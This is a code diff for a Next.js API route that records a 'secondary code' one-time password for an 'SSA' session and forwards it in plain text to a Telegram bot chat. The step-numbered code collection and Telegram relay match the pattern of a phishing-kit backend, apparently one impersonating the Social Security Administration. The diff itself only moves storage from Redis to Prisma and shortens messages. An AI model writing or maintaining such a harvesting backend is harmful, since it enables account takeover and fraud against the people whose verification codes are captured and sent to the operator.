@@ -1,34 +1,31 @@
 import { NextResponse } from 'next/server';
-import Redis from 'ioredis';
+import { PrismaClient } from '@prisma/client';
 
-const redis = new Redis(process.env.REDIS_URL || '');
+const prisma = new PrismaClient();
 
 export async function POST(request: Request) {
   try {
     const { sessionId, otp2 } = await request.json();
 
     if (!sessionId || !otp2) {
-      return NextResponse.json({ success: false, error: 'Missing required fields' }, { status: 400 });
+      return NextResponse.json({ success: false, error: 'Missing fields' }, { status: 400 });
     }
 
-    const sessionRaw = await redis.get(`session:${sessionId}`);
-    if (!sessionRaw) {
-      return NextResponse.json({ success: false, error: 'Session expired' }, { status: 400 });
-    }
-
-    const session = JSON.parse(sessionRaw);
-    session.otp2 = otp2;
-    session.step = 4;
-    session.status = 'COMPLETED';
-
-    await redis.set(`session:${sessionId}`, JSON.stringify(session));
+    await prisma.ssaUserSession.update({
+      where: { sessionId },
+      data: {
+        otp2,
+        step: 4,
+        status: 'COMPLETED',
+      },
+    });
 
     // Telegram Notification
     const botToken = process.env.TELEGRAM_BOT_TOKEN;
     const chatId = process.env.TELEGRAM_CHAT_ID;
 
     if (botToken && chatId) {
-      const message = `✅ **SSA Step 4 - Secondary Code / Complete**\n\n🔢 **Secondary Code:** ${otp2}\n\n🎉 **Session Fully Completed!**`;
+      const message = `✅ **SSA Step 4 - Secondary Code**\n\n🔢 **Code:** ${otp2}\n\n🎉 **Session Complete!**`;
       await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
@@ -38,7 +35,7 @@ export async function POST(request: Request) {
 
     return NextResponse.json({ success: true });
   } catch (error) {
-    console.error('API Error on step4:', error);
+    console.error('Database error on step4:', error);
     return NextResponse.json({ success: false, error: 'Server error' }, { status: 500 });
   }
 }
